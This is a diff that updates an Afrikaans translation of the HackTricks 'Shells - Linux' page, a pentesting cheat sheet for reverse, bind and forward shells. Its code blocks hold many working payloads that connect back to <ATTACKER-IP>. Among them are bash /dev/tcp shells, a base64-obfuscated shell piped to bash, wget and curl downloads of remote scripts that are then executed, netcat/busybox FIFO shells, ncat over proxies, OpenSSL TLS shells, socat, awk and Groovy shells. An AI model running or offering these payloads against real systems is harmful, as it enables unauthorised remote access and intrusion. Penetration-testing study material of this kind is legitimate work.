@@ -1,14 +1,14 @@
-# Shells - Linux
+# <span class="translation-source-anchor" id="shells---linux"></span>Dop - Linux
 
 {{#include ../../banners/hacktricks-training.md}}
 
-**As jy vrae oor enige van hierdie shells het, kan jy dit nagaan by** [**https://explainshell.com/**](https://explainshell.com/).<sup>[[9]](#references)</sup>
+**As jy vrae oor enige van hierdie doppe het, kan jy dit nagaan met** [**https://explainshell.com/**](https://explainshell.com/).<sup>[[9]](#references)</sup>
 
-## Full TTY
+## <span class="translation-source-anchor" id="full-tty"></span>Volledige TTY
 
-**Sodra jy 'n reverse shell kry,**[ **lees hierdie bladsy om 'n full TTY te verkry**](full-ttys.md)**.**
+**Sodra jy ’n omgekeerde dop verkry het**[ **lees hierdie bladsy om ’n volledige TTY te kry**](full-ttys.md).
 
-Die basiese reverse-shell-payloads hieronder is ook in die HighOn.Coffee- en PayloadsAllTheThings-cheat sheets gedokumenteer; verifieer die beskikbaarheid van die interpreter en utilities op die teiken voordat jy een kies.<sup>[[1]](#references)[[4]](#references)</sup>
+Die basiese loonvragte vir omgekeerde doppe wat hieronder versamel is, word ook in die HighOn.Coffee- en PayloadsAllTheThings-bedrogvelle gedokumenteer; bevestig dat die nodige interpreteerder en nutsprogramme op die teiken beskikbaar is voordat jy een kies.<sup>[[1]](#references)[[4]](#references)</sup>
 
 ## Bash | sh
 
@@ -25,9 +25,9 @@ exec 5<>/dev/tcp/<ATTACKER-IP>/<PORT>; while read line 0<&5; do $line 2>&5 >&5; 
 exec >&0
 ```
 
-Moenie vergeet om met ander shells te toets nie: sh, ash, bsh, csh, ksh, zsh, pdksh, tcsh en bash.
+Onthou om ook met ander doppe te kyk: sh, ash, bsh, csh, ksh, zsh, pdksh, tcsh en bash.
 
-### Simboolveilige shell
+### <span class="translation-source-anchor" id="symbol-safe-shell"></span>Dop wat simbole veilig hanteer
 
 ```bash
 #If you need a more stable connection do:
@@ -38,30 +38,30 @@ bash -c 'bash -i >& /dev/tcp/<ATTACKER-IP>/<PORT> 0>&1'
 echo bm9odXAgYmFzaCAtYyAnYmFzaCAtaSA+JiAvZGV2L3RjcC8xMC44LjQuMTg1LzQ0NDQgMD4mMScK | base64 -d | bash 2>/dev/null
 ```
 
-#### Shell-verduideliking
+#### <span class="translation-source-anchor" id="shell-explanation"></span>Verduideliking van die dop
 
-Die volgende punte som Bash se gedokumenteerde interaktiewe gedrag en gedrag met herleiding op:<sup>[[10]](#references)[[11]](#references)</sup>
+Die volgende punte som Bash se gedokumenteerde gedrag vir interaktiewe gebruik en herleiding op:<sup>[[10]](#references)[[11]](#references)</sup>
 
-1. **`bash -i`**: Hierdie deel van die opdrag begin ’n interaktiewe (`-i`) Bash-shell.
-2. **`>&`**: Hierdie deel van die opdrag is ’n kortnotasie vir **die herleiding van beide standaarduitvoer** (`stdout`) en **standaardfout** (`stderr`) na **dieselfde bestemming**.
+1. **`bash -i`**: Hierdie deel van die opdrag begin ’n interaktiewe (`-i`) Bash-dop.
+2. **`>&`**: Hierdie deel van die opdrag is ’n kort notasie vir **die herleiding van beide standaardafvoer** (`stdout`) en **standaardfout** (`stderr`) na dieselfde **bestemming**.
 3. **`/dev/tcp/<ATTACKER-IP>/<PORT>`**: Dit is ’n spesiale lêer wat **’n TCP-verbinding met die gespesifiseerde IP-adres en poort verteenwoordig**.
-   - Deur **die uitvoer- en foutstrome na hierdie lêer te herlei**, stuur die opdrag effektief die uitvoer van die interaktiewe shell-sessie na die aanvaller se masjien.
-4. **`0>&1`**: Hierdie deel van die opdrag **herlei standaardinvoer (`stdin`) na dieselfde bestemming as standaarduitvoer (`stdout`)**.
+   - Deur **die afvoer- en foutstrome na hierdie lêer te herlei**, stuur die opdrag effektief die afvoer van die interaktiewe dop-sessie na die aanvaller se masjien.
+4. **`0>&1`**: Hierdie deel van die opdrag **herlei standaardinvoer (`stdin`) na dieselfde bestemming as standaardafvoer (`stdout`)**.
 
-### Skep in ’n lêer en voer uit
+### <span class="translation-source-anchor" id="create-in-file-and-execute"></span>Skep in ’n lêer en voer uit
 
 ```bash
 echo -e '#!/bin/bash\nbash -i >& /dev/tcp/1<ATTACKER-IP>/<PORT> 0>&1' > /tmp/sh.sh; bash /tmp/sh.sh;
 wget http://<IP attacker>/shell.sh -P /tmp; chmod +x /tmp/shell.sh; /tmp/shell.sh
 ```
 
-## Forward Shell
+## <span class="translation-source-anchor" id="forward-shell"></span>Aanwaartse dop
 
-Wanneer RCE beskikbaar is, maar ’n reverse shell deur ’n firewall, NAT of uitgaande filtering geblokkeer word, kan ’n forward shell oor die RCE-kanaal ’n semi-interaktiewe sessie bied.<sup>[[12]](#references)</sup>
+Wanneer RCE beskikbaar is, maar ’n omgekeerde dop deur ’n brandmuur, NAT of uitgaande filtrering geblokkeer word, kan ’n aanwaartse dop oor die RCE-kanaal ’n semi-interaktiewe sessie bied.<sup>[[12]](#references)</sup>
 
-’n Aanbevole hulpmiddel hiervoor is [toboggan](https://github.com/n3rada/toboggan.git), wat ’n opdraguitvoeringsprimitief in ’n interaktiewe sessie verpak.<sup>[[12]](#references)</sup>
+’n Aanbevole hulpmiddel hiervoor is [toboggan](https://github.com/n3rada/toboggan.git), wat ’n primitief vir opdraguitvoering in ’n interaktiewe sessie omskep.<sup>[[12]](#references)</sup>
 
-Om toboggan te gebruik, skep ’n Python-module wat by die RCE-konteks van jou teikenstelsel pas; die koppelvlak van die module verwag ’n `execute(command, timeout)`-funksie wat opdraguitvoer terugstuur.<sup>[[12]](#references)</sup> Byvoorbeeld, ’n module genaamd `nix.py` kan soos volg gestruktureer word:
+Om toboggan te gebruik, skep ’n Python-module wat by die RCE-konteks van jou teikenstelsel pas; sy module-koppelvlak vereis ’n funksie `execute(command, timeout)` wat die afvoer van die opdrag teruggee.<sup>[[12]](#references)</sup> Byvoorbeeld, ’n module genaamd `nix.py` kan soos volg gestruktureer word:
 
 ```python3
 import jwt
@@ -87,23 +87,23 @@ def execute(command: str, timeout: float = None) -> str:
     return response.text
 ```
 
-Voer die module uit met toboggan se huidige opdragreëlvorm:<sup>[[12]](#references)</sup>
+Voer die module uit met toboggan se huidige opdragreëlformaat:<sup>[[12]](#references)</sup>
 
 ```shell
 toboggan nix.py
 ```
 
-Dit begin die interaktiewe sessie. Vir die ingeboude Burp Suite-backend, gebruik `toboggan --request burp_request.xml`; vir ’n command-wrapper-backend, gebruik `toboggan --exec-wrapper '<command_template>'`.<sup>[[12]](#references)</sup>
+Dit begin die interaktiewe sessie. Gebruik vir die ingeboude Burp Suite-agterkant `toboggan --request burp_request.xml`; gebruik vir ’n opdrag-omhulsel-agterkant `toboggan --exec-wrapper '<command_template>'`.<sup>[[12]](#references)</sup>
 
-Nog ’n moontlikheid is die `IppSec`-forward-shell-implementering [**https://github.com/IppSec/forward-shell**](https://github.com/IppSec/forward-shell).<sup>[[13]](#references)</sup>
+Nog ’n moontlikheid is die `IppSec`-implementering van ’n aanwaartse dop [**https://github.com/IppSec/forward-shell**](https://github.com/IppSec/forward-shell).<sup>[[13]](#references)</sup>
 
 Jy moet die volgende dele wysig:<sup>[[13]](#references)</sup>
 
 - Die URL van die kwesbare gasheer
-- Die voorvoegsel en agtervoegsel van jou payload (indien enige)
-- Die manier waarop die payload gestuur word (headers? data? ekstra inligting?)
+- Die voor- en agtervoegsel van jou loonvrag (indien enige)
+- Die manier waarop die loonvrag gestuur word (opskrifte? data? bykomende inligting?)
 
-Daarna kan jy **opdragte stuur** of die **`upgrade`-opdrag** gebruik om ’n volledige PTY te kry; die implementering kontroleer die uitvoer met ’n benaderde interval van 1,3 sekondes.<sup>[[13]](#references)</sup>
+Dan kan jy **opdragte stuur** of die **`upgrade`-opdrag** gebruik om ’n volledige PTY te kry; die implementering peil die uitvoer met ’n benaderde interval van 1,3 sekondes.<sup>[[13]](#references)</sup>
 
 ## Netcat
 
@@ -117,7 +117,7 @@ rm -f /tmp/bkpipe;mknod /tmp/bkpipe p;/bin/sh 0</tmp/bkpipe | nc <ATTACKER-IP> <
 
 ## BusyBox
 
-BusyBox kombineer baie nutsprogramme in een klein uitvoerbare lêer en is algemeen op klein of ingebedde Linux-stelsels. As daar geen selfstandige `nc` is nie, kyk of BusyBox dit beskikbaar stel:<sup>[[8]](#references)[[19]](#references)</sup>
+BusyBox kombineer baie nutsprogramme in een klein uitvoerbare lêer en is algemeen op klein of ingebedde Linux-stelsels. As daar nie ’n selfstandige `nc` is nie, kyk of BusyBox dit beskikbaar stel:<sup>[[8]](#references)[[19]](#references)</sup>
 
 ```bash
 busybox --list-full | grep -E '(^|/)nc$'
@@ -125,7 +125,7 @@ busybox nc <ATTACKER-IP> <PORT> -e /bin/sh
 busybox nc <ATTACKER-IP> <PORT> -e sh
 ```
 
-As `busybox nc` bestaan maar interaktiewe uitvoering onbetroubaar is, pas die FIFO-patroon uit die `nc`-afdeling by daardie applet aan:<sup>[[2]](#references)[[8]](#references)</sup>
+As `busybox nc` bestaan, maar interaktiewe uitvoering onbetroubaar is, pas die FIFO-patroon uit die `nc`-afdeling by daardie applet aan:<sup>[[2]](#references)[[8]](#references)</sup>
 
 ```bash
 rm -f /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|busybox nc <ATTACKER-IP> <PORT> >/tmp/f
@@ -133,7 +133,7 @@ rm -f /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|busybox nc <ATTACKER-IP> <
 
 ## gsocket
 
-Gaan die amptelike ontplooiingsinstruksies na by [https://www.gsocket.io/deploy/].<sup>[[14]](#references)</sup>
+Raadpleeg die amptelike ontplooiingsinstruksies by [https://www.gsocket.io/deploy/](https://www.gsocket.io/deploy/).<sup>[[14]](#references)</sup>
 
 ```bash
 bash -c "$(curl -fsSL gsocket.io/x)"
@@ -217,9 +217,9 @@ victim> ncat <ip> <port,eg.443> --ssl  -c  "bash -i 2>&1"
 attacker> ncat -l <port,eg.443> --ssl
 ```
 
-### Via ’n eksplisiete uitgaande proxy
+### <span class="translation-source-anchor" id="through-an-explicit-outbound-proxy"></span>Deur ’n uitdruklike uitgaande instaanbediener
 
-As die teiken ’n HTTP `CONNECT`- of SOCKS-proxy kan bereik, maar nie ’n direkte TCP-verbinding met die listener kan open nie, gebruik **Ncat** in connect-modus. Die proxy moet ’n tonnel na die listener se gasheer en poort toelaat; `CONNECT` stuur eers ná opstelling grepe aan, dus is ’n gewone shell **nie** HTTP-verkeer nie, en ook nie geënkripteer bloot omdat dit ’n HTTP-proxy gebruik nie.<sup>[[20]](#references)[[21]](#references)[[22]](#references)</sup>
+As die teiken ’n HTTP-`CONNECT`- of SOCKS-instaanbediener kan bereik, maar nie ’n direkte TCP-verbinding met die luisteraar kan open nie, gebruik **Ncat** in verbindingsmodus. Die instaanbediener moet ’n tonnel na die luisteraar se gasheer en poort toelaat; `CONNECT` stuur eers ná opstelling grepe aan, dus is ’n gewone dop **nie** HTTP-verkeer nie en word dit ook nie geënkripteer bloot omdat dit ’n HTTP-instaanbediener gebruik nie.<sup>[[20]](#references)[[21]](#references)[[22]](#references)</sup>
 
 ```bash
 # Attacker: expose a listener reachable from the proxy
@@ -232,7 +232,7 @@ ncat --proxy <PROXY_HOST>:<PROXY_PORT> --proxy-type http --exec "/bin/sh -i" <AT
 ncat --proxy <PROXY_HOST>:<PROXY_PORT> --proxy-type socks5 --exec "/bin/sh -i" <ATTACKER_HOST> 443
 ```
 
-Vir ’n geënkripteerde proxy aanvaar Ncat `--proxy-auth` of `NCAT_PROXY_AUTH` (laasgenoemde vermy dat aanmeldbesonderhede in opdragargumente verskyn).<sup>[[23]](#references)</sup> Die proxy los bestemmingsgasheername by verstek op; gebruik slegs `--proxy-dns local` wanneer plaaslike naamomskakeling nodig is.<sup>[[23]](#references)</sup> As die proxy TLS of toepassingsprotokolle buiten `CONNECT` afdwing, gebruik ’n geskikte geënkripteerde transport eerder as om aan te neem dat poort 443 ’n raw shell verbloem; sien [tunneling and port forwarding](../tunneling-and-port-forwarding.md) vir WebSocket-gebaseerde transport.<sup>[[22]](#references)[[24]](#references)</sup>
+Vir ’n geverifieerde instaanbediener aanvaar Ncat `--proxy-auth` of `NCAT_PROXY_AUTH` (laasgenoemde voorkom dat aanmeldbesonderhede in opdragargumente geplaas word).<sup>[[23]](#references)</sup> Bestemmingsgasheername word by verstek deur die instaanbediener opgelos; gebruik `--proxy-dns local` slegs wanneer plaaslike naamoplossing nodig is.<sup>[[23]](#references)</sup> As die instaanbediener TLS of toepassingsprotokolle buiten `CONNECT` afdwing, gebruik ’n geskikte geënkripteerde vervoer eerder as om aan te neem dat poort 443 ’n rou dop verbloem; sien [tonneling en poortaanstuur](../tunneling-and-port-forwarding.md) vir WebSocket-gebaseerde vervoer.<sup>[[22]](#references)[[24]](#references)</sup>
 
 ## Golang
 
@@ -294,7 +294,7 @@ or
 https://gitlab.com/0x4ndr3/blog/blob/master/JSgen/JSgen.py
 ```
 
-## Zsh (ingeboude TCP)
+## <span class="translation-source-anchor" id="zsh-built-in-tcp"></span>Zsh (ingeboude TCP)
 
 ```bash
 # Requires no external binaries; leverages zsh/net/tcp module
@@ -303,7 +303,7 @@ zsh -c 'zmodload zsh/net/tcp; ztcp <ATTACKER-IP> <PORT>; zsh -i <&$REPLY >&$REPL
 
 ## Rustcat (rcat)
 
-[https://github.com/robiot/rustcat](https://github.com/robiot/rustcat) – moderne netcat-agtige luisteraar, geskryf in Rust.<sup>[[5]](#references)</sup>
+[https://github.com/robiot/rustcat](https://github.com/robiot/rustcat) – ’n moderne netcat-agtige luisteraar, geskryf in Rust.<sup>[[5]](#references)</sup>
 
 ```bash
 # Attacker – interactive listener with history & tab-completion
@@ -315,13 +315,13 @@ curl -L https://github.com/robiot/rustcat/releases/download/v3.0.0/rcat-v3.0.0-l
   && /tmp/rcat connect -s /bin/bash <ATTACKER-IP> 55600
 ```
 
-Die kenmerke wat die projek dokumenteer, sluit in:<sup>[[5]](#references)</sup>
-- Command history en tab completion in interaktiewe modus
-- `-s` om die shell executable te kies wat deur `connect` gebruik word
+Kenmerke wat deur die projek gedokumenteer word, sluit in:<sup>[[5]](#references)</sup>
+- Opdraggeskiedenis en oortjievoltooiing in interaktiewe modus
+- `-s` om die dopuitvoerbare lêer te kies wat deur `connect` gebruik word
 
 ## pwncat-cs
 
-As jy reeds **enige raw reverse shell** het, maar ’n listener wil hê wat ’n bruikbaarder sessie kan opstel, kan `pwncat-cs` die verbinding hanteer en ’n remote PTY probeer opstel.<sup>[[7]](#references)</sup>
+As jy reeds **enige rou omgekeerde dop** het, maar ’n luisteraar wil hê wat ’n bruikbaarder sessie kan opstel, kan `pwncat-cs` die verbinding hanteer en ’n afgeleë PTY probeer opstel.<sup>[[7]](#references)</sup>
 
 ```bash
 # Attacker - catch a plain reverse shell and auto-upgrade it when possible
@@ -332,11 +332,11 @@ pwncat-cs -lp 4444
 bash -c 'bash -i >& /dev/tcp/<ATTACKER-IP>/4444 0>&1'
 ```
 
-Dit ondersteun ook **geënkripteerde** `ssl-bind`- en `ssl-connect`-kanale, sodat jy dit met `ncat --ssl`- of `socat OPENSSL:`-payloads kan gebruik wanneer jy transport encryption benodig.<sup>[[7]](#references)</sup>
+Dit ondersteun ook **geënkripteerde** `ssl-bind`- en `ssl-connect`-kanale, sodat jy dit met `ncat --ssl`- of `socat OPENSSL:`-ladingkode kan kombineer wanneer jy enkripsie vir die vervoer nodig het.<sup>[[7]](#references)</sup>
 
-## revsh (geënkripteer en pivot-gereed)
+## <span class="translation-source-anchor" id="revsh-encrypted--pivot-ready"></span>revsh (geënkripteer en gereed vir pivoting)
 
-`revsh` is ’n klein C-kliënt/bediener wat ’n volledige TTY oor ’n **geënkripteerde Diffie-Hellman-tonnel** bied en opsioneel ’n **TUN/TAP**-koppelvlak kan koppel vir VPN-agtige reverse pivoting.<sup>[[6]](#references)</sup>
+`revsh` is ’n klein C-kliënt/bediener wat ’n volledige TTY oor ’n **geënkripteerde Diffie-Hellman-tonnel** bied en opsioneel ’n **TUN/TAP** -koppelvlak kan koppel vir omgekeerde VPN-agtige pivoting.<sup>[[6]](#references)</sup>
 
 ```bash
 # Build after preparing the OpenSSL dependency as described in the repository README
@@ -350,15 +350,15 @@ revsh -c 0.0.0.0:443
 ```
 
 Nuttige vlae wat deur `revsh` gedokumenteer word, sluit in:<sup>[[6]](#references)</sup>
-- `-b`: bind-shell-modus (aktiveer dit aan albei kante)
+- `-b`: bind-dopmodus (aktiveer dit aan albei kante)
 - `-D [LHOST:]LPORT` of `-B [RHOST:]RPORT`: dinamiese SOCKS 4/4a/5-aanstuur
-- `-x`: deaktiveer outomatiese opstelling van proxies, insluitend die verstek TUN/TAP-opstelling
+- `-x`: deaktiveer outomatiese opstelling van instaanbedieners, insluitend die verstek-TUN/TAP-opstelling
 
-Die geënkripteerde tonnel voorkom dat shell-verkeer as gewone teks blootgestel word, maar omseil nie op sy eie netwerkbeleid nie.<sup>[[6]](#references)</sup>
+Die geënkripteerde tonnel voorkom dat dopverkeer as gewone teks blootgestel word, maar omseil nie op sigself netwerkbeleid nie.<sup>[[6]](#references)</sup>
 
 ## OpenSSL
 
-Hierdie afdeling gebruik OpenSSL se `req`-, `s_server`- en `s_client`-opdragte om ’n sertifikaat te skep en ’n shell oor TLS te dra.<sup>[[15]](#references)[[16]](#references)[[17]](#references)</sup>
+Hierdie afdeling gebruik OpenSSL se `req`-, `s_server`- en `s_client`-opdragte om ’n sertifikaat te skep en ’n dop oor TLS te dra.<sup>[[15]](#references)[[16]](#references)[[17]](#references)</sup>
 
 Die aanvaller (Kali)
 
@@ -367,7 +367,7 @@ openssl req -x509 -newkey rsa:4096 -keyout key.pem -out cert.pem -days 365 -node
 openssl s_server -quiet -key key.pem -cert cert.pem -port <l_port>
 ```
 
-Die Slagoffer
+Die slagoffer
 
 ```bash
 #Linux - one-port TLS shell using a named pipe
@@ -377,7 +377,7 @@ mkfifo /tmp/.s; /bin/sh -i </tmp/.s 2>&1 | openssl s_client -quiet -connect <ATT
 mkfifo /tmp/.s; /bin/sh -i </tmp/.s 2>&1 | openssl s_client -quiet -servername <DOMAIN> -verify_return_error -verify_hostname <DOMAIN> -connect <ATTACKER_IP>:<PORT> >/tmp/.s; rm /tmp/.s
 ```
 
-Jy kan steeds die klassieke **two-listener**-patroon gebruik wanneer jy afsonderlike invoer-/uitvoerkanale wil hê.<sup>[[16]](#references)[[17]](#references)</sup>
+Jy kan steeds die klassieke **twee-luisteraars** -patroon gebruik wanneer jy invoer- en uitvoerkanale geskei wil hou.<sup>[[16]](#references)[[17]](#references)</sup>
 
 ```bash
 #Linux
@@ -391,14 +391,14 @@ openssl.exe s_client -quiet -connect <ATTACKER_IP>:<PORT1>|cmd.exe|openssl s_cli
 
 [https://github.com/andrew-d/static-binaries](https://github.com/andrew-d/static-binaries)
 
-### Bind shell
+### <span class="translation-source-anchor" id="bind-shell"></span>Bind-dop
 
 ```bash
 victim> socat TCP-LISTEN:1337,reuseaddr,fork EXEC:bash,pty,stderr,setsid,sigint,sane
 attacker> socat FILE:`tty`,raw,echo=0 TCP:<victim_ip>:1337
 ```
 
-### Reverse shell
+### <span class="translation-source-anchor" id="reverse-shell"></span>Omgekeerde dop
 
 ```bash
 attacker> socat TCP-LISTEN:1337,reuseaddr FILE:`tty`,raw,echo=0
@@ -411,7 +411,7 @@ victim> socat TCP4:<attackers_ip>:1337 EXEC:bash,pty,stderr,setsid,sigint,sane
 awk 'BEGIN {s = "/inet/tcp/0/<IP>/<PORT>"; while(42) { do{ printf "shell>" |& s; s |& getline c; if(c){ while ((c |& getline) > 0) print $0 |& s; close(c); } } while(c != "exit") close(s); }}' /dev/null
 ```
 
-## Finger
+## <span class="translation-source-anchor" id="finger"></span>Vinger
 
 **Aanvaller**
 
@@ -419,7 +419,7 @@ awk 'BEGIN {s = "/inet/tcp/0/<IP>/<PORT>"; while(42) { do{ printf "shell>" |& s;
 while true; do nc -l 79; done
 ```
 
-Om die opdrag te stuur, skryf dit neer, druk enter en druk CTRL+D (om STDIN te stop).<sup>[[3]](#references)</sup>
+Om die opdrag te stuur, skryf dit neer, druk Enter en druk CTRL+D (om STDIN te stop).<sup>[[3]](#references)</sup>
 
 **Slagoffer**
 
@@ -456,13 +456,13 @@ BEGIN {
 
 ## Xterm
 
-Dit sal probeer om aan jou stelsel op poort 6001 te koppel.<sup>[[2]](#references)</sup>
+Dit sal probeer om op poort 6001 aan jou stelsel te koppel.<sup>[[2]](#references)</sup>
 
 ```bash
 xterm -display 10.0.0.1:1
 ```
 
-Om die reverse shell op te vang, gebruik ’n X server wat op poort 6001 luister, soos hieronder getoon.<sup>[[2]](#references)</sup>
+Om die terugverbinding-dop op te vang, gebruik ’n X-bediener wat op poort 6001 luister, soos hieronder getoon.<sup>[[2]](#references)</sup>
 
 ```bash
 # Authorize host
@@ -473,7 +473,7 @@ Xnest :1
 
 ## Groovy
 
-deur [frohoff](https://gist.github.com/frohoff/fed1ffaab9b9beeb1c76). LET WEL: Java reverse shell werk ook vir Groovy.<sup>[[18]](#references)</sup>
+deur [frohoff](https://gist.github.com/frohoff/fed1ffaab9b9beeb1c76). LET WEL: Die Java-terugverbinding-dop werk ook vir Groovy.<sup>[[18]](#references)</sup>
 
 ```bash
 String host="localhost";
@@ -484,29 +484,29 @@ Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new
 
 ## <span class="translation-source-anchor" id="references"></span>Verwysings
 
-- [1] [Reverse Shell-Kitsgids: PHP, ASP, Netcat, Bash & Python](https://highon.coffee/blog/reverse-shell-cheat-sheet/)
-- [2] [Reverse Shell-Kitsgids](https://pentestmonkey.net/cheat-sheet/shells/reverse-shell-cheat-sheet)
-- [3] [Gebruik van Whois en Finger vir Reverse Shells](https://tcm1911.github.io/posts/whois-and-finger-reverse-shell/)
-- [4] [PayloadsAllTheThings - Reverse Shell-kitsgids](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md)
-- [5] [rustcat - Die moderne poortluisteraar en reverse shell](https://github.com/robiot/rustcat)
-- [6] [revsh - ’n Reverse shell met terminalondersteuning, datatonneling en gevorderde pivoting-vermoëns](https://github.com/emptymonkey/revsh)
-- [7] [pwncat (pwncat-cs) - post-exploitation-platform](https://github.com/calebstewart/pwncat)
+- [1] [Terugverbinding-dop-cheat sheet: PHP, ASP, Netcat, Bash en Python](https://highon.coffee/blog/reverse-shell-cheat-sheet/)
+- [2] [Terugverbinding-dop-cheat sheet](https://pentestmonkey.net/cheat-sheet/shells/reverse-shell-cheat-sheet)
+- [3] [Whois en Finger vir terugverbinding-doppe gebruik](https://tcm1911.github.io/posts/whois-and-finger-reverse-shell/)
+- [4] [PayloadsAllTheThings - Cheat sheet vir terugverbinding-doppe](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Reverse%20Shell%20Cheatsheet.md)
+- [5] [rustcat - Die moderne poortluisteraar en terugverbinding-dop](https://github.com/robiot/rustcat)
+- [6] [revsh - ’n Terugverbinding-dop met terminaalondersteuning, datatonnelering en gevorderde pivot-vermoëns](https://github.com/emptymonkey/revsh)
+- [7] [pwncat (pwncat-cs) - platform vir na-uitbuiting](https://github.com/calebstewart/pwncat)
 - [8] [busybox | GTFOBins](https://gtfobins.org/gtfobins/busybox/)
 - [9] [explainshell.com](https://explainshell.com/)
 - [10] [Bash-verwysingshandleiding: Herleidings](https://www.gnu.org/s/bash/manual/html_node/Redirections.html)
 - [11] [Bash-verwysingshandleiding: Bash aanroep](https://www.gnu.org/software/bash/manual/html_node/Invoking-Bash.html)
 - [12] [toboggan](https://github.com/n3rada/toboggan)
 - [13] [forward-shell](https://github.com/IppSec/forward-shell)
-- [14] [Global Socket-ontplooiingsinstruksies](https://www.gsocket.io/deploy/)
+- [14] [Globale Socket-ontplooiingsinstruksies](https://www.gsocket.io/deploy/)
 - [15] [openssl-req](https://docs.openssl.org/4.0/man1/openssl-req/)
 - [16] [openssl-s_server](https://docs.openssl.org/master/man1/openssl-s_server/)
 - [17] [openssl-s_client](https://docs.openssl.org/master/man1/openssl-s_client/)
-- [18] [Suiwer Groovy/Java Reverse Shell](https://gist.github.com/frohoff/fed1ffaab9b9beeb1c76)
+- [18] [Suiwer Groovy/Java-terugwaartse dop](https://gist.github.com/frohoff/fed1ffaab9b9beeb1c76)
 - [19] [BusyBox](https://busybox.net/about.html)
-- [20] [Ncat-proxying](https://nmap.org/ncat/guide/ncat-proxy.html)
+- [20] [Ncat-instaanbediener](https://nmap.org/ncat/guide/ncat-proxy.html)
 - [21] [Ncat-opdraguitvoering](https://nmap.org/ncat/guide/ncat-exec.html)
 - [22] [RFC 9110: CONNECT](https://www.rfc-editor.org/rfc/rfc9110.html#section-9.3.6)
 - [23] [Ncat-verwysingsgids](https://nmap.org/book/ncat-man.html)
-- [24] [wstunnel README](https://github.com/erebe/wstunnel/blob/main/README.md)
+- [24] [wstunnel-LEESMY](https://github.com/erebe/wstunnel/blob/main/README.md)
 
 {{#include ../../banners/hacktricks-training.md}}
